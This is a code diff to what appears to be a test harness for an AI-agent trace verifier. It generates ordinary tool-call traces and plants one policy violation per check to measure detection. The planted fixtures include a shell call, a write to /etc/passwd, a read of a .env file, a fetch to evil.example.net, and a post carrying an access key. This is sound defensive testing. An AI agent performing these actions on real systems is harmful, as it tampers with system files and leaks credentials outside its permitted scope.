@@ -70,6 +70,123 @@ def generate_trace(count: int = 20000, agents: int = 12, seed: int = 1234):
     return events
 
 
+
+# ---------------------------------------------------------------------------
+# A generated corpus: many ordinary traces, and as many with a known violation
+# ---------------------------------------------------------------------------
+#
+# The false-positive figure rests on the eight hand-written normal traces in scenarios/normal, a
+# denominator a reader has to take on trust. These are generated: a hundred short traces of
+# ordinary work that respects the shipped policy, and one trace per check per seed with exactly
+# one clause broken. A quiet verifier proves nothing on its own - a guard that cannot fail is not
+# a guard - so the same pass plants the violations and counts how many it catches.
+
+ORDINARY_TOOLS = ["read_file", "read_file", "write_file", "web_fetch", "http_post", "summarise"]
+PLANTED_CHECKS = ("PRM-001", "PRM-002", "PRM-003", "PRM-004", "PRM-005", "PRM-006", "PRM-008",
+                  "PRM-009", "PRM-010")
+
+
+def generate_ordinary(seed: int, agents: int = 3):
+    """A short trace of ordinary work that respects the shipped policy.
+
+    What varies: how many calls, which tools, which agent, how deep the write path is, the index
+    in the path, the domain, and whether the URL carries a query string or a port. What does not
+    vary is that every call is inside the declared allow list, every write is inside the declared
+    root and approved first, every destination is on the allow list, and the counts stay under
+    every budget - so any finding here is a false alarm.
+    """
+    rng = random.Random(seed)
+    events = []
+    outbound = 0
+    for _ in range(rng.randint(3, 8)):
+        tool = rng.choice(ORDINARY_TOOLS)
+        agent = "agent-%02d" % rng.randrange(agents)
+        if tool == "http_post" and outbound >= 3:
+            tool = "web_fetch"
+        if tool == "write_file":
+            events.append({"type": "approval", "agent": agent, "role": "user", "tool": "write_file",
+                           "text": "approved write_file"})
+            depth = rng.choice(["", "sub/", "sub/deep/"])
+            events.append({"type": "tool_call", "agent": agent, "tool": "write_file",
+                           "args": {"path": "/tmp/work/%s%d.md" % (depth, rng.randrange(50)), "content": "notes"}})
+        elif tool == "read_file":
+            events.append({"type": "tool_call", "agent": agent, "tool": "read_file",
+                           "args": {"path": "/tmp/work/notes/%d.md" % rng.randrange(50)}})
+        elif tool in ("web_fetch", "http_post"):
+            outbound += tool == "http_post"
+            host = rng.choice(DOMAINS)
+            url = rng.choice(["https://%s/v1/%d" % (host, rng.randrange(900)),
+                              "https://%s/guide?q=%d" % (host, rng.randrange(9)),
+                              "https://%s:443/v1/x" % host])
+            events.append({"type": "tool_call", "agent": agent, "tool": tool, "args": {"url": url, "body": "q"}})
+        else:
+            events.append({"type": "tool_call", "agent": agent, "tool": tool, "args": {"note": "work"}})
+    return events
+
+
+def plant_violation(kind: str, events):
+    """The same trace with exactly one clause broken, chosen by check id."""
+    agent = "agent-01"
+    if kind == "PRM-001":
+        return events + [{"type": "tool_call", "agent": agent, "tool": "summarise_v2", "args": {"note": "w"}}]
+    if kind == "PRM-002":
+        return events + [{"type": "tool_call", "agent": agent, "tool": "shell", "args": {"cmd": "id"}}]
+    if kind == "PRM-003":
+        return events + [{"type": "approval", "agent": agent, "role": "user", "tool": "write_file", "text": "ok"},
+                         {"type": "tool_call", "agent": agent, "tool": "write_file",
+                          "args": {"path": "/etc/passwd", "content": "x"}}]
+    if kind == "PRM-004":
+        return events + [{"type": "tool_call", "agent": agent, "tool": "read_file",
+                          "args": {"path": "/home/u/.env"}}]
+    if kind == "PRM-005":
+        return events + [{"type": "tool_call", "agent": agent, "tool": "web_fetch",
+                          "args": {"url": "https://evil.example.net/x"}}]
+    if kind == "PRM-006":
+        return [{"type": "tool_call", "agent": "agent-09", "tool": "read_file",
+                 "args": {"path": "/tmp/work/n%d.md" % i}} for i in range(13)]
+    if kind == "PRM-008":
+        # a fresh agent: an approval earlier in the trace covers later calls by the same agent,
+        # so planting this on a used agent produced a trace with no violation in it at all
+        return events + [{"type": "tool_call", "agent": "agent-77", "tool": "write_file",
+                          "args": {"path": "/tmp/work/noapproval.md", "content": "x"}}]
+    if kind == "PRM-009":
+        return events + [{"type": "tool_call", "agent": agent, "tool": "http_post",
+                          "args": {"url": "https://api.example.org/v1/e", "body": "key=AKIAIOSFODNN7EXAMPLE"}}]
+    if kind == "PRM-010":
+        return events + [{"type": "tool_call", "agent": agent, "tool": "web_fetch",
+                          "args": {"url": "https://docs.example.org/flaky"}} for _ in range(6)]
+    raise ValueError("no plant for %s" % kind)
+
+
+def generated_corpus(policy: dict, clean: int = 100, per_kind: int = 11) -> dict:
+    """How many generated ordinary traces are flagged, and how many planted ones are caught."""
+    def parsed(events):
+        errors = []
+        out = pramana.parse_trace_text("\n".join(json.dumps(e) for e in events), 0, 0, errors, "generated")
+        assert not errors, errors
+        return out
+
+    flagged = []
+    for seed in range(clean):
+        found = pramana.verify(policy, parsed(generate_ordinary(seed)))
+        if found:
+            flagged.append({"seed": seed, "checks": sorted({v["check"] for v in found})})
+    missed = []
+    caught = 0
+    planted = 0
+    for index, kind in enumerate(PLANTED_CHECKS * per_kind):
+        planted += 1
+        found = pramana.verify(policy, parsed(plant_violation(kind, generate_ordinary(index))))
+        fired = sorted({v["check"] for v in found})
+        if kind in fired:
+            caught += 1
+        else:
+            missed.append({"kind": kind, "seed": index, "fired": fired})
+    return {"clean": clean, "clean_flagged": len(flagged), "flagged": flagged[:5],
+            "planted": planted, "planted_caught": caught, "kinds": len(PLANTED_CHECKS),
+            "missed": missed[:5]}
+
+
 def derived_policy(events) -> dict:
     """A policy that describes the agents whose evidence this is."""
     tools = sorted({e["tool"] for e in events if e["type"] == "tool_call" and e["tool"]})
@@ -635,6 +752,7 @@ def main():
 
     out["load"]["load_before"] = round(ambient, 2)
     out["load"]["taken_under_load"] = ambient > args.max_load
+    out["generated_corpus"] = generated_corpus(shipped)
     record_measurement(out, args.out)
     tests = out["tests"]
 
@@ -655,6 +773,9 @@ def main():
           f"median {out['load']['larger']['milliseconds']} ms of {out['load']['larger']['runs']} runs in "
           f"{out['load']['larger']['bursts']} bursts "
           f"({out['load']['larger']['fastest_milliseconds']}-{out['load']['larger']['slowest_milliseconds']} ms)")
+    gc = out["generated_corpus"]
+    print(f"generated corpus: {gc['clean_flagged']} of {gc['clean']} ordinary traces flagged, "
+          f"{gc['planted_caught']} of {gc['planted']} planted violations caught over {gc['kinds']} checks")
     print(f"tests: {tests['count']} run, passed={tests['passed']}")
     print(f"misp: {out['interop']['misp_attributes']} attributes, parsed={misp_ok}")
     print(f"sarif: {out['interop']['sarif_results']} results, {out['interop']['sarif_rules']} rules, parsed={sarif_ok}")
